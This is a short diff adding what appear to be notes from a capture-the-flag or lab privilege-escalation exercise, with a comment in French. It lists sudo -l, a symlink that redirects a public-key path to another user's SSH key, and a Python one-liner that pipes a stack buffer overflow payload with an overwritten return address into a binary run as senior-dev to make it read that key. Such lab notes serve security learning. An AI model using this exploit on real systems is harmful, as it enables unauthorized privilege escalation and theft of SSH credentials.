@@ -1,0 +1,9 @@
+sudo -l
+
+ln -sf /home/junior-dev/.ssh/senior_ssh /home/junior-dev/.ssh/id_rsa.pub
+
+python3 -c "import sys; sys.stdout.buffer.write(b'A'*152 + b'\x77\x11\x40\x00\x00\x00\x00\x00\n')" | sudo -u senior-dev ./read-pub-ssh
+
+pourquoi b'A'*152 + b'\x77\x11\x40\x00\x00\x00\x00\x00\n' ??
+
+pour remplir la memoire de la fonction et changer sa valeur de retour pour lui faire executer read_ssh
